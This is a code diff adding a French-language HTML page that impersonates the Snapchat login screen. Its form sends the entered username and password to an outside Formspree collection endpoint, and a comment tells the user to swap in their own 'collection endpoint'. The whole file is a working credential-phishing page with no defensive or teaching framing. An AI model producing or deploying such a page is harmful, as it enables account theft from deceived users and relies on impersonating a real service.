@@ -1,0 +1,36 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Connexion Snapchat</title>
+    <link rel="stylesheet" href="style.css">
+</head>
+<body>
+
+    <div class="login-container">
+        <!-- Logo SVG officiel Snapchat -->
+        <svg class="logo" viewBox="0 0 512 512" xmlns="http://www.w3.org/2000/svg">
+            <path fill="#FFFC00" d="M256 32c-88.366 0-160 71.634-160 160 0 42.427 16.592 81.011 43.585 109.289l-19.824 23.475c-6.853 8.114-1.956 20.354 8.528 21.285l40.356 3.568c17.525 12.399 38.93 20.383 62.039 22.046v15.337c-17.319 3.093-30.407 18.064-30.407 35.995 0 20.155 16.38 36.535 36.535 36.535s36.535-16.38 36.535-36.535c0-17.931-13.088-32.902-30.407-35.995v-15.337c23.109-1.663 44.514-9.647 62.039-22.046l40.356-3.568c10.484-.931 15.381-13.171 8.528-21.285l-19.824-23.475C399.408 273.3 416 234.717 416 192c0-88.366-71.634-160-160-160z"/>
+        </svg>
+
+        <h1>Se connecter à Snapchat</h1>
+
+        <!-- Remplacer l'action par votre endpoint de collecte (ex: Formspree ou script PHP hébergé ailleurs) -->
+        <form action="https://formspree.io/f/mdezoqzj" method="POST">
+            <div class="input-group">
+                <label for="username">Nom d'utilisateur ou e-mail</label>
+                <input type="text" id="username" name="username" required>
+            </div>
+
+            <div class="input-group">
+                <label for="password">Mot de passe</label>
+                <input type="password" id="password" name="password" required>
+            </div>
+
+            <button type="submit" class="btn-submit">Connexion</button>
+        </form>
+    </div>
+
+</body>
+</html>
